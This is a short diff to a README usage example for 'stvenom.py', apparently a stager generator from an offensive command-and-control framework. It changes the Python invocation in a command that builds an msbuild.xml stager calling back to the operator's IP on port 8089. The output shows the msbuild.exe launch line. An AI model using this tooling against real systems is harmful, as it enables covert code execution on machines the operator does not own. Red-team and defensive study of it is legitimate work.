@@ -19,7 +19,7 @@ optional arguments:
 
 Example:
 ```
-$ python ./stvenom.py msbuild http 8089 --ip $(ip -4 addr show wlp2s0 | grep -oP '(?<=inet\s)\d+(\.\d+){3}')
+$ python3.7 stvenom.py msbuild http 8089 --ip $(ip -4 addr show wlp2s0 | grep -oP '(?<=inet\s)\d+(\.\d+){3}')
 [+] Generated stager to msbuild.xml
 [*] Launch with 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\msbuild.exe msbuild.xml'
 [+] Generated resource file: msbuild.res
